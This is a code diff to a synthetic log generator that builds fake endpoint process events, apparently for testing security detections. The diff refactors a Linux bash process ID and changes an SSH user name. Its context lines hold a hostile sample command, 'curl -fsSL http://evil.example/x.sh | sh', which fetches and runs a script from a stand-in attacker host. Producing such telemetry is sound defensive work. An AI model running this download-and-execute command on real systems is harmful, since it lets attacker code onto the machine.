@@ -3,10 +3,16 @@ namespace siphai_log_streamer
 pub const PROC_STREAM: str = "logs-endpoint.events.process-default"
 pub const POWERSHELL_PID: u64 = 4212
 pub const POWERSHELL_EXE: str = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+pub const LINUX_BASH_PID: u64 = 4300
 
 pub fn powershell_entity_id() -> str {
     let win = workstation_07()
     make_entity_id("${win.id}:${POWERSHELL_PID}:${POWERSHELL_EXE}")
+}
+
+pub fn linux_bash_entity_id() -> str {
+    let linux = web_prod_01()
+    make_entity_id("${linux.id}:${LINUX_BASH_PID}:/usr/bin/bash")
 }
 
 /// Encodes an ASCII/UTF-8 string as UTF-16LE bytes and then standard Base64.
@@ -119,8 +125,8 @@ pub fn gen_powershell(
     let linux_exe = "/usr/bin/bash"
     let linux_args: Vec<str> = [linux_exe.clone(), "-c", "curl -fsSL http://evil.example/x.sh | sh"]
     let linux_cmd = "/usr/bin/bash -c \"curl -fsSL http://evil.example/x.sh | sh\""
-    let linux_pid: u64 = 4300
-    let sshd_pid: u64 = 900
+    let linux_pid: u64 = LINUX_BASH_PID
+    let sshd_pid: u64 = SSH_SUCCESS_PID
     let sshd_start = ts_add_ms(linux_ts, 0 - (3 * 60 + 11) * 1000)
 
     let linux_parent = obj()
@@ -128,14 +134,14 @@ pub fn gen_powershell(
     linux_parent.str_field("entity_id", make_entity_id("${linux_host.id}:${sshd_pid}:sshd"))
     linux_parent.str_field("name", "sshd")
     linux_parent.str_field("executable", "/usr/sbin/sshd")
-    linux_parent.str_field("command_line", "sshd: deploy@pts/0")
-    linux_parent.str_list_field("args", ["sshd:", "deploy@pts/0"])
+    linux_parent.str_field("command_line", "sshd: admin@pts/0")
+    linux_parent.str_list_field("args", ["sshd:", "admin@pts/0"])
     linux_parent.u64_field("args_count", 2)
     linux_parent.str_field("start", format_ts(sshd_start))
 
     let linux_proc = obj()
     linux_proc.u64_field("pid", linux_pid)
-    linux_proc.str_field("entity_id", make_entity_id("${linux_host.id}:${linux_pid}:${linux_exe}"))
+    linux_proc.str_field("entity_id", linux_bash_entity_id())
     linux_proc.str_field("name", "bash")
     linux_proc.str_field("executable", linux_exe)
     linux_proc.str_field("command_line", linux_cmd)
@@ -148,7 +154,7 @@ pub fn gen_powershell(
 
     let linux_extra = obj()
     linux_extra.val_field("process", linux_proc.build())
-    match linux_user_ecs("deploy") {
+    match linux_user_ecs("admin") {
         .Some(u) => linux_extra.val_field("user", move u)
         .None => ()
     }
